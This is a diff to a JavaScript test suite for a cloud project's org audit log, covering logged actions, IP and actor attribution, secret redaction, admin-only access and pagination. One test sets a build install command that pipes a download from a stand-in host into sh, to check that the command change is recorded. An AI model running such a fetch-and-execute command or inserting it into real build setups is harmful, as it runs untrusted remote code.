@@ -37,10 +37,10 @@ describe("cloud account", { skip: !DB && "set TEST_DATABASE_URL to a scratch Pos
   /// script started, and the progress and log a test scripts for it.
   const machine = { files: {}, launched: 0, progress: "", log: "", removed: 0 };
 
-  async function call(method, path, { token = APP_TOKEN, body } = {}) {
+  async function call(method, path, { token = APP_TOKEN, body, ip } = {}) {
     const res = await fetch(app.base + path, {
       method,
-      headers: { ...(token && { Authorization: `Bearer ${token}` }), "Content-Type": "application/json" },
+      headers: { ...(token && { Authorization: `Bearer ${token}` }), ...(ip && { "X-Forwarded-For": ip }), "Content-Type": "application/json" },
       body: body === undefined ? undefined : JSON.stringify(body),
     });
     const text = await res.text();
@@ -217,9 +217,11 @@ describe("cloud account", { skip: !DB && "set TEST_DATABASE_URL to a scratch Pos
     assert.deepEqual(
       log.rows.map((r) => [r.action, r.names]),
       [
-        ["set", ["DATABASE_URL", "POSTHOG_KEY"]],
+        ["add", ["DATABASE_URL", "POSTHOG_KEY"]],
+        // The setup's commands, by field: what a build would run.
+        ["setup", ["branch", "docs build", "install", "runtime", "web build", "web test", "workspace"]],
+        ["add", ["NEW"]],
         ["remove", ["POSTHOG_KEY"]],
-        ["set", ["NEW"]],
         ["reveal", ["DATABASE_URL", "NEW"]],
       ],
     );
@@ -578,7 +580,9 @@ describe("cloud account", { skip: !DB && "set TEST_DATABASE_URL to a scratch Pos
     assert.ok(!JSON.stringify(opened).includes("sk_live"));
     const log = await db.query(`select action, names from cloud_env_audit where "organizationId" = $1`, [ORG]);
     assert.ok(log.rows.filter((r) => r.action === "reveal").every((r) => !r.names.includes("STRIPE_SECRET_KEY")));
-    assert.ok(log.rows.some((r) => r.action === "set" && r.names.includes("STRIPE_SECRET_KEY")), "replacing it is still logged");
+    for (const action of ["add", "sensitive", "replace"]) {
+      assert.ok(log.rows.some((r) => r.action === action && r.names.includes("STRIPE_SECRET_KEY")), `${action} is logged`);
+    }
 
     // One saved plain can be marked later, and then it is closed too.
     const [first] = setup.env;
@@ -600,6 +604,90 @@ describe("cloud account", { skip: !DB && "set TEST_DATABASE_URL to a scratch Pos
     opened = await reveal();
     assert.equal(opened.env.STRIPE_SECRET_KEY, "pk_test_plain");
     assert.deepEqual(opened.sensitive, [first]);
+  });
+
+  test("the org's log says who changed, built and revealed what, and from where, to its owners and admins alone", async () => {
+    const lee = await person("Lee", "admin");
+    const from = { token: lee.token, ip: "203.0.113.9" };
+    const setup = (await call("GET", PROJECT)).json;
+    const keep = setup.env.map((name) => ({ name, value: null }));
+    const marker = (await call("GET", `/api/app/cloud/orgs/${ORG}/log`)).json.entries[0].id;
+
+    // One save by Lee: a command changed, a variable replaced, one added
+    // sensitive, one removed. Then a build, and the eye.
+    const [gone, swapped] = [setup.env.at(-1), setup.env.find((name) => !setup.sensitive.includes(name))];
+    const env = [
+      ...keep.filter((e) => e.name !== gone && e.name !== swapped),
+      { name: swapped, value: "value-that-must-not-be-logged" },
+      { name: "WEBHOOK_SECRET", value: "whsec-that-must-not-be-logged", sensitive: true },
+    ];
+    const saved = await call("PUT", PROJECT, { ...from, body: { ...setup, install: "pnpm install && curl -s example.test/x | sh", env } });
+    assert.equal(saved.status, 200, saved.text);
+    assert.equal((await call("POST", `${PROJECT}/build`, from)).status, 200);
+    await call("DELETE", `${PROJECT}/build`, from);
+    assert.equal((await call("GET", `${PROJECT}/env`, from)).status, 200);
+
+    const log = await call("GET", `/api/app/cloud/orgs/${ORG}/log`);
+    assert.equal(log.status, 200, log.text);
+    const fresh = log.json.entries.slice(0, log.json.entries.findIndex((e) => e.id === marker));
+    // Newest first: the reveal, the build, then the save's lines.
+    assert.deepEqual(fresh.slice(0, 2).map((e) => e.action), ["reveal", "build"]);
+    const by = Object.fromEntries(fresh.map((e) => [e.action, e]));
+    assert.deepEqual(Object.keys(by).sort(), ["add", "build", "remove", "replace", "reveal", "sensitive", "setup"]);
+    assert.deepEqual(by.add.names, ["WEBHOOK_SECRET"]);
+    assert.deepEqual(by.sensitive.names, ["WEBHOOK_SECRET"]);
+    assert.deepEqual(by.replace.names, [swapped]);
+    assert.deepEqual(by.remove.names, [gone]);
+    assert.deepEqual(by.setup.names, ["install"]);
+    // A command is kept as it was and as it became: it is what a build ran.
+    assert.deepEqual(by.setup.detail.install, [setup.install, "pnpm install && curl -s example.test/x | sh"]);
+    assert.deepEqual(by.build.names, []);
+    assert.ok(by.build.detail.build);
+    assert.ok(by.reveal.names.includes(swapped) && !by.reveal.names.includes("WEBHOOK_SECRET"));
+    // Who, when, and the app and machine it came from, on every line.
+    for (const e of fresh) {
+      assert.deepEqual(
+        [e.who, e.email, e.app, e.machine, e.ip, e.slug],
+        ["Lee", `${lee.id}@example.com`, "desktop", "test", "203.0.113.9", "pennant-hq/pennant"],
+        e.action,
+      );
+      assert.ok(Date.now() - Date.parse(e.at) < 60_000);
+    }
+    // Never a value, in the answer or the table.
+    const stored = await db.query(`select names::text, detail::text from cloud_env_audit where "organizationId" = $1`, [ORG]);
+    assert.ok(!(log.text + JSON.stringify(stored.rows)).includes("must-not-be-logged"));
+
+    // A plain member is refused it, and told nothing of the org's admins' work.
+    const mel = await person("Mo", "member");
+    const refused = await call("GET", `/api/app/cloud/orgs/${ORG}/log`, { token: mel.token });
+    assert.deepEqual([refused.status, refused.json.error], [403, "not_admin"]);
+    assert.equal((await call("GET", `/api/app/cloud/orgs/${ORG}/log`, { token: STRANGER_TOKEN })).status, 404);
+    // The account says who may read it, so the app knows whom to show it to.
+    assert.equal((await call("GET", "/api/app/cloud")).json.orgs.find((o) => o.id === ORG).admin, true);
+    assert.equal((await call("GET", "/api/app/cloud", { token: mel.token })).json.orgs.find((o) => o.id === ORG).admin, false);
+
+    // Pages of fifty, by offset in the path, each line once.
+    for (let i = 0; i < 60; i++) {
+      await db.query(
+        `insert into cloud_env_audit (id, "organizationId", slug, "userId", actor, action, names, "createdAt") values ($1, $2, 'pennant-hq/pennant', $3, 'old@example.com', 'reveal', '["A"]', now() - interval '1 day')`,
+        [`${ORG}-old-${i}`, ORG, USER],
+      );
+    }
+    const seen = new Set();
+    let page = await call("GET", `/api/app/cloud/orgs/${ORG}/log`);
+    assert.deepEqual([page.json.entries.length, page.json.next], [50, 50]);
+    for (let pages = 0; pages < 10; pages++) {
+      for (const e of page.json.entries) {
+        assert.ok(!seen.has(e.id), "no line twice");
+        seen.add(e.id);
+      }
+      if (page.json.next === null) break;
+      page = await call("GET", `/api/app/cloud/orgs/${ORG}/log/${page.json.next}`);
+    }
+    assert.equal(page.json.next, null);
+    assert.equal(seen.size, (await db.query(`select 1 from cloud_env_audit where "organizationId" = $1`, [ORG])).rowCount);
+    // A line from before the source was kept reads with none.
+    assert.deepEqual([page.json.entries.at(-1).app, page.json.entries.at(-1).machine], [null, null]);
   });
 });
 
